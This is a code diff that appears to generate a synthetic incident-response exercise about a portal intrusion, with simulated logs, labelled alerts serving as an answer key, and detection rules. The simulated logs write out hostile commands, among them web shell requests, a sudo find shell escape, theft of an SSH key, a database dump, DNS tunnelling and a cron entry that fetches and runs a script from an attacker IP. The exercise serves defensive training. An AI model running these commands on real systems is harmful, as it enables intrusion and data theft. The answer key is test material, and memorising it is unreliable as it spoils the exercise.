@@ -947,3 +947,180 @@ S6_NOTES = [
 
 def s6_notes_jsonl():
     return jl([{"note_id": n, "alert_evidence": ev, "ai_note": ai} for n, ev, ai, *_ in S6_NOTES])
+
+
+# ---------------- Capstone: the Nairobi portal intrusion ----------------
+CAP_DAY = datetime(2027, 11, 3, tzinfo=UTC)
+CAP_IP = "203.0.113.66"
+CAP_DOMAIN = "kfl-cdn-sync.test"
+CAP_HOSTS = {"nbo-portal01": "10.40.1.20", "nbo-db01": "10.40.1.30", "nbo-web02": "10.40.1.21", "nbo-web03": "10.40.1.22", "nbo-jump01": "10.40.0.5"}
+CAP_SCOPE = {"hosts": {"nbo-portal01", "nbo-db01", "nbo-web02"}, "accounts": {"www-data", "deploy", "portal-backup"},
+             "ips": {CAP_IP}, "domains": {CAP_DOMAIN}, "decoys": {"nbo-web03", "nbo-jump01", "w.kamau", "10.40.0.5"}}
+CAP_KEY_EVENTS = [
+    ("01:12", r"upload|invoice-scan\.php"), ("01:13", r"invoice-scan\.php|web ?shell|c=id"), ("01:14", r"\.env"),
+    ("01:20", r"sudo|find"), ("01:22", r"id_ed25519|ssh key"), ("01:25", r"deploy|nbo-db01"), ("01:31", r"pg_dump"),
+    ("01:38", r"dns|kfl-cdn-sync|tunnel"), ("02:40", r"ListBuckets|portal-backup|s3"), ("02:41", r"GetObject|kfl-nbo-backups"),
+    ("02:55", r"CreateAccessKey"), ("03:05", r"cron|curl"), ("03:10", r"nbo-web02"),
+]
+
+
+def cap_alerts():
+    rng = random.Random(20271103)
+    TP, FP, BTP = "true_positive", "false_positive", "benign_true_positive"
+    rows = [
+        (TP, "01:13:11", "Web shell request", "high", "nbo-portal01", "-", "GET /uploads/invoice-scan.php?c=id 200 from 203.0.113.66"),
+        (TP, "01:20:32", "Sudo shell escape", "high", "nbo-portal01", "www-data", "sudo -n /usr/bin/find . -exec /bin/sh ; as www-data"),
+        (TP, "01:31:13", "Database dump by interactive user", "high", "nbo-db01", "deploy", "pg_dump -U kfl customers -f /tmp/.c.sql"),
+        (TP, "01:45:00", "High volume of TXT queries to one domain", "medium", "nbo-db01", "-", "1,800 TXT queries to *.d.kfl-cdn-sync.test in 10 minutes"),
+        (TP, "02:55:31", "IAM access key created", "high", "aws", "portal-backup", "CreateAccessKey for portal-backup from 203.0.113.66"),
+        (FP, "00:10:00", "Web shell request", "high", "nbo-web03", "-", "GET /static/shell.css 200 (stylesheet named shell.css)"),
+        (FP, "23:15:00", "Database dump by interactive user", "high", "nbo-db01", "postgres", "pg_dump run by cron job kfl-nightly-backup as postgres"),
+        (FP, "22:05:00", "High volume of TXT queries to one domain", "medium", "nbo-mail01", "-", "TXT queries to _dmarc and _domainkey records of many domains (mail server)"),
+        (BTP, "21:30:00", "IAM access key created", "medium", "aws", "w.kamau", "CreateAccessKey for ci-deploy by w.kamau during CHG-1450 (key rotation)"),
+        (BTP, "20:00:00", "SSH logon from jump host", "low", "nbo-db01", "deploy", "Accepted publickey for deploy from 10.40.0.5 (nbo-jump01) during CHG-1451"),
+        (FP, "19:12:00", "Sudo shell escape", "high", "nbo-web03", "w.kamau", "sudo /usr/bin/systemctl restart nginx by an administrator (the rule matches any sudo started from a shell)"),
+        (BTP, "18:40:00", "Port scan detected", "medium", "nbo-portal01", "-", "10.10.5.5 scanned nbo-portal01 (authorised vulnerability scanner)"),
+    ]
+    out, key = [], {}
+    for i, (v, hms, rule, sev, host, user, det) in enumerate(rows, 1):
+        t = _t(hms, CAP_DAY) if hms < "12" else _t(hms, CAP_DAY - timedelta(days=1))
+        aid = f"C-{900 + i}"
+        out.append({"id": aid, "time": _iso(t), "rule": rule, "severity": sev, "host": host, "user": user, "details": det})
+        key[aid] = v
+    rng.shuffle(out)
+    return out, key
+
+
+CAP_CHANGES = """change,start_utc,end_utc,description,owner
+CHG-1450,2027-11-02T21:00:00Z,2027-11-02T22:00:00Z,Rotate the ci-deploy IAM access key,w.kamau
+CHG-1451,2027-11-02T19:30:00Z,2027-11-02T20:30:00Z,Database maintenance on nbo-db01 via nbo-jump01,w.kamau
+"""
+CAP_ASSETS = """host,ip,role,criticality,notes
+nbo-portal01,10.40.1.20,customer portal (PHP),critical,internet-facing; uploads to /var/www/portal/uploads
+nbo-web02,10.40.1.21,marketing website,medium,internet-facing
+nbo-web03,10.40.1.22,static content,low,
+nbo-db01,10.40.1.30,customer database (PostgreSQL),critical,customer names phone numbers addresses shipment history
+nbo-jump01,10.40.0.5,admin jump host,high,the only approved source of admin SSH
+nbo-mail01,10.40.1.40,mail server,high,
+10.10.5.5,10.10.5.5,vulnerability scanner,medium,authorised
+aws:kfl-nbo-backups,,S3 bucket with nightly portal and database backups,critical,written by IAM user portal-backup from nbo-portal01 (NAT 41.90.64.10)
+"""
+
+
+def cap_data():
+    """Return ({filename: text}, s3_bytes) for the capstone evidence."""
+    rng = random.Random(20271104)
+    H = CAP_HOSTS
+    # web access log, Apache combined format with Nairobi offset +0300
+    web = []
+    def wl(t, ip, req, status, size, ua="Mozilla/5.0 (Windows NT 10.0; Win64; x64)"):
+        lt = t + timedelta(hours=3)
+        web.append((t, f'{ip} - - [{lt:%d/%b/%Y:%H:%M:%S} +0300] "{req} HTTP/1.1" {status} {size} "-" "{ua}"'))
+    for _ in range(9000):
+        t = CAP_DAY - timedelta(hours=rng.uniform(-4, 44))
+        ip = f"41.{rng.randint(60, 90)}.{rng.randint(0, 255)}.{rng.randint(1, 254)}"
+        req = rng.choice(["GET /", "GET /track?id=KFL-" + str(rng.randint(10000, 99999)), "GET /static/app.js", "GET /login", "POST /login",
+                          "POST /upload.php", "GET /uploads/photo_" + str(rng.randint(1000, 9999)) + ".jpg"])
+        wl(t, ip, req, 200, rng.randint(300, 40000))
+    wl(_t("01:12:44", CAP_DAY), CAP_IP, "POST /upload.php", 200, 512, "python-requests/2.31")
+    for k, c in enumerate(["id", "cat%20/var/www/portal/.env", "sudo%20-l", "sudo%20-n%20/usr/bin/find%20.%20-exec%20/bin/sh%20-c%20id%20%5C;"]):
+        wl(_t("01:13:10", CAP_DAY) + timedelta(seconds=[0, 52, 380, 561][k]), CAP_IP, f"GET /uploads/invoice-scan.php?c={c}", 200, 210, "python-requests/2.31")
+    web.sort(key=lambda x: x[0])
+    # Linux process events (auditd EXECVE, normalised)
+    proc = []
+    def pe(hms, host, user, image, cmd, parent):
+        proc.append({"time": _iso(_t(hms, CAP_DAY)), "host": host, "User": user, "Image": image, "CommandLine": cmd, "ParentImage": parent})
+    pe("01:13:10", "nbo-portal01", "www-data", "/usr/bin/id", "id", "/usr/sbin/php-fpm8.3")
+    pe("01:14:02", "nbo-portal01", "www-data", "/usr/bin/cat", "cat /var/www/portal/.env", "/usr/sbin/php-fpm8.3")
+    pe("01:19:30", "nbo-portal01", "www-data", "/usr/bin/sudo", "sudo -l", "/usr/sbin/php-fpm8.3")
+    pe("01:20:31", "nbo-portal01", "www-data", "/usr/bin/sudo", "sudo -n /usr/bin/find . -exec /bin/sh -c id ;", "/usr/sbin/php-fpm8.3")
+    pe("01:20:31", "nbo-portal01", "root", "/usr/bin/find", "/usr/bin/find . -exec /bin/sh -c id ;", "/usr/bin/sudo")
+    pe("01:22:05", "nbo-portal01", "root", "/usr/bin/cat", "cat /home/deploy/.ssh/id_ed25519", "/bin/sh")
+    pe("01:25:39", "nbo-portal01", "root", "/usr/bin/ssh", "ssh -i /tmp/.k deploy@10.40.1.30", "/bin/sh")
+    pe("01:31:12", "nbo-db01", "deploy", "/usr/bin/pg_dump", "pg_dump -U kfl customers -f /tmp/.c.sql", "/bin/bash")
+    pe("01:37:58", "nbo-db01", "deploy", "/usr/bin/python3", "python3 /tmp/.d.py /tmp/.c.sql d.kfl-cdn-sync.test", "/bin/bash")
+    pe("03:05:00", "nbo-portal01", "root", "/usr/bin/crontab", "crontab -l | { cat; echo '* * * * * curl -s http://203.0.113.66/p.sh | sh'; } | crontab -", "/bin/sh")
+    pe("03:10:22", "nbo-web02", "deploy", "/usr/bin/sudo", "sudo crontab -e", "/bin/bash")
+    pe("03:11:40", "nbo-web02", "root", "/usr/bin/crontab", "crontab -l | { cat; echo '*/5 * * * * curl -s http://203.0.113.66/p.sh | sh'; } | crontab -", "/bin/sh")
+    for d in (1, 0):
+        base = CAP_DAY - timedelta(days=d)
+        proc.append({"time": _iso(base - timedelta(minutes=45)), "host": "nbo-db01", "User": "postgres", "Image": "/usr/bin/pg_dump",
+                     "CommandLine": "pg_dump -U kfl customers -Fc -f /backup/customers.dump", "ParentImage": "/usr/sbin/cron"})
+    for _ in range(5000):
+        t = CAP_DAY - timedelta(hours=rng.uniform(-4, 44))
+        host = rng.choice(list(H))
+        img, cmd, par, u = rng.choice([("/usr/bin/php", "php /var/www/portal/cron/cleanup.php", "/usr/sbin/cron", "www-data"),
+                                       ("/usr/bin/curl", "curl -s https://api.kfl.example/health", "/usr/sbin/cron", "root"),
+                                       ("/usr/bin/apt-get", "apt-get -qq update", "/usr/bin/unattended-upgrade", "root"),
+                                       ("/usr/bin/systemctl", "systemctl restart nginx", "/usr/bin/sudo", "root"),
+                                       ("/usr/bin/sudo", "sudo /usr/bin/systemctl restart nginx", "/bin/bash", "w.kamau"),
+                                       ("/usr/bin/find", "find /var/www/portal/uploads -mtime +30 -delete", "/usr/sbin/cron", "www-data")])
+        proc.append({"time": _iso(t), "host": host, "User": u, "Image": img, "CommandLine": cmd, "ParentImage": par})
+    proc.sort(key=lambda e: e["time"])
+    # Linux auth (UTC, syslog normalised to JSON)
+    auth = [{"time": _iso(_t("01:25:40", CAP_DAY)), "host": "nbo-db01", "program": "sshd", "user": "deploy", "src_ip": H["nbo-portal01"], "auth_method": "publickey",
+             "message": "Accepted publickey for deploy from 10.40.1.20 port 51522 ssh2: ED25519 SHA256:kflDeployKey"},
+            {"time": _iso(_t("03:10:05", CAP_DAY)), "host": "nbo-web02", "program": "sshd", "user": "deploy", "src_ip": H["nbo-portal01"], "auth_method": "publickey",
+             "message": "Accepted publickey for deploy from 10.40.1.20 port 51990 ssh2: ED25519 SHA256:kflDeployKey"}]
+    for _ in range(400):
+        t = CAP_DAY - timedelta(hours=rng.uniform(-4, 44))
+        h = rng.choice(["nbo-db01", "nbo-web02", "nbo-web03", "nbo-portal01"])
+        u = rng.choice(["deploy", "w.kamau"])
+        auth.append({"time": _iso(t), "host": h, "program": "sshd", "user": u, "src_ip": "10.40.0.5", "auth_method": "publickey",
+                     "message": f"Accepted publickey for {u} from 10.40.0.5 port {rng.randint(40000, 60000)} ssh2"})
+    auth.sort(key=lambda e: e["time"])
+    # DNS (Zeek dns.log JSON, epoch ts)
+    dns = []
+    t = _t("01:38:03", CAP_DAY)
+    n = 0
+    while t < _t("02:21:00", CAP_DAY):
+        lab = "".join(rng.choice("abcdefghijklmnopqrstuvwxyz234567") for _ in range(60))
+        dns.append({"ts": t.timestamp(), "id.orig_h": H["nbo-db01"], "query": f"{lab}.{n:05d}.d.{CAP_DOMAIN}", "qtype_name": "TXT", "rcode_name": "NOERROR"})
+        t += timedelta(seconds=rng.uniform(0.2, 0.7))
+        n += 1
+    for _ in range(12000):
+        t = CAP_DAY - timedelta(hours=rng.uniform(-4, 44))
+        dns.append({"ts": t.timestamp(), "id.orig_h": rng.choice(list(H.values()) + ["10.40.1.40"]),
+                    "query": rng.choice(["api.kfl.example", "deb.debian.org", "s3.af-south-1.amazonaws.com", "_dmarc.example.org", "selector1._domainkey.example.net"]),
+                    "qtype_name": rng.choice(["A", "AAAA", "A", "TXT"]), "rcode_name": "NOERROR"})
+    dns.sort(key=lambda e: e["ts"])
+    # CloudTrail
+    ct = []
+    def ce(t, name, ip, ua, user="portal-backup", extra=None):
+        e = {"eventTime": t.strftime("%Y-%m-%dT%H:%M:%SZ"), "eventSource": "s3.amazonaws.com" if name in ("ListBuckets", "GetObject", "PutObject", "ListObjects") else "iam.amazonaws.com",
+             "eventName": name, "awsRegion": "af-south-1", "sourceIPAddress": ip, "userAgent": ua,
+             "userIdentity": {"type": "IAMUser", "userName": user, "accessKeyId": f"key-{user}-01"}}
+        e.update(extra or {})
+        ct.append(e)
+    s3 = 0
+    ce(_t("02:40:15", CAP_DAY), "ListBuckets", CAP_IP, "aws-cli/2.17.0")
+    ce(_t("02:40:40", CAP_DAY), "ListObjects", CAP_IP, "aws-cli/2.17.0", extra={"requestParameters": {"bucketName": "kfl-nbo-backups"}})
+    for k in range(14):
+        b = rng.randint(240_000_000, 300_000_000)
+        s3 += b
+        ce(_t("02:41:02", CAP_DAY) + timedelta(seconds=40 * k), "GetObject", CAP_IP, "aws-cli/2.17.0",
+           extra={"requestParameters": {"bucketName": "kfl-nbo-backups", "key": f"db/customers-2027-10-{20 + k % 10:02d}.dump"}, "additionalEventData": {"bytesTransferredOut": b}})
+    ce(_t("02:55:30", CAP_DAY), "CreateAccessKey", CAP_IP, "aws-cli/2.17.0", extra={"requestParameters": {"userName": "portal-backup"}})
+    ce(_t("21:30:00", CAP_DAY - timedelta(days=1)), "CreateAccessKey", "41.90.64.12", "console.amazonaws.com", user="w.kamau", extra={"requestParameters": {"userName": "ci-deploy"}})
+    for d in (2, 1, 0):
+        for k in range(3):
+            ce(CAP_DAY - timedelta(days=d) + timedelta(hours=0, minutes=5 + k), "PutObject", "41.90.64.10", "aws-sdk-php/3.300",
+               extra={"requestParameters": {"bucketName": "kfl-nbo-backups", "key": f"portal/backup-{k}.tgz"}, "additionalEventData": {"bytesTransferredIn": rng.randint(10_000_000, 20_000_000)}})
+    ct.sort(key=lambda e: e["eventTime"])
+    readme = ("Capstone evidence: KFL Nairobi. Clocks:\n- web-access.log: Apache combined, Nairobi local time with explicit +0300 offset\n"
+              "- linux-process.jsonl, linux-auth.jsonl: UTC\n- dns.jsonl: Zeek, ts in Unix epoch seconds (UTC)\n- cloudtrail.jsonl: eventTime UTC\n"
+              "Context: assets.csv, changes.csv. The portal's .env holds the portal-backup IAM key (value removed from this copy).\n")
+    files = {"web-access.log": "\n".join(l for _, l in web) + "\n", "linux-process.jsonl": jl(proc), "linux-auth.jsonl": jl(auth),
+             "dns.jsonl": jl(dns), "cloudtrail.jsonl": jl(ct), "assets.csv": CAP_ASSETS, "changes.csv": CAP_CHANGES, "README.txt": readme}
+    return files, s3
+
+
+CAP_ATTACK_GROUPS = {
+    "sudo find shell escape": lambda e: "find" in e.get("CommandLine", "") and "-exec /bin/sh" in e.get("CommandLine", "") and e.get("User") == "www-data",
+    "pg_dump by interactive user": lambda e: e.get("CommandLine", "").startswith("pg_dump") and e.get("User") == "deploy",
+    "cron download and run": lambda e: "crontab" in e.get("CommandLine", "") and "| sh" in e.get("CommandLine", ""),
+    "DNS tunnel TXT queries": lambda e: str(e.get("query", "")).endswith(".d." + CAP_DOMAIN),
+    "IAM access key created from new IP": lambda e: e.get("eventName") == "CreateAccessKey" and e.get("sourceIPAddress") == CAP_IP,
+    "S3 backup download from new IP": lambda e: e.get("eventName") == "GetObject" and e.get("sourceIPAddress") == CAP_IP,
+    "SSH key logon from web server": lambda e: e.get("program") == "sshd" and e.get("src_ip") == CAP_HOSTS["nbo-portal01"],
+}
